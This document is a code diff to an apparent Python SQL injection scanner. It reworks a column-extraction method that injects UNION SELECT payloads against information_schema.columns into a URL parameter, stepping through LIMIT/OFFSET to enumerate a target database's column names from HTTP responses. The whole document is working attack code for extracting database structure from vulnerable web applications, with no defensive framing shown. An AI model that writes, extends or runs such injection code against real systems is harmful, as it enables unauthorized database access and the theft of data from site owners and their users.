@@ -479,32 +479,36 @@ class SQLiScanner:
             table_encoded = table.replace("'", "\\'") 
             
             for prefix in prefixes:
-                payload_parts = ['NULL'] * col_count
-                # Use GROUP_CONCAT for columns
-                payload_parts[0] = "GROUP_CONCAT(column_name SEPARATOR '|||')"
-                payload_str = ','.join(payload_parts)
-                
-                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.columns WHERE table_schema='{db_encoded}' AND table_name='{table_encoded}'"
-                test_url = self._inject_payload(url, param_name, payload)
-                response = self.session.get(test_url, timeout=self.timeout)
-                
-                if response.status_code == 200:
-                    if '|||' in response.text:
-                        parts = response.text.split('|||')
+                # Try multiple columns with LIMIT/OFFSET
+                for offset in range(0, 15):
+                    payload_parts = ['NULL'] * col_count
+                    payload_parts[0] = 'column_name'
+                    payload_str = ','.join(payload_parts)
+                    
+                    payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.columns WHERE table_schema='{db_encoded}' AND table_name='{table_encoded}' LIMIT 1 OFFSET {offset}"
+                    test_url = self._inject_payload(url, param_name, payload)
+                    
+                    try:
+                        response = self.session.get(test_url, timeout=self.timeout)
                         
-                        for part in parts:
-                            clean = re.sub(r'<[^>]+>', '', part)
+                        if response.status_code == 200 and len(response.content) > 1000:
+                            clean = re.sub(r'<[^>]+>', ' ', response.text)
                             col_match = re.search(r'\b([a-zA-Z_][a-zA-Z0-9_]{0,64})\b', clean)
+                            
                             if col_match:
                                 col_name = col_match.group(1)
                                 if len(col_name) >= 2 and col_name not in columns:
                                     columns.append(col_name)
-                        
-                        if columns:
-                            logger.info(f"    [+] Extracted {len(columns)} columns from '{database}.{table}'")
+                                    logger.info(f"    [+] Found column: {col_name}")
+                        else:
                             break
+                    except:
+                        break
+                
+                if columns:
+                    break
             
-            return columns[:20]
+            return columns[:10]
         except Exception as e:
             logger.error(f"Column extraction error: {e}")
             return []
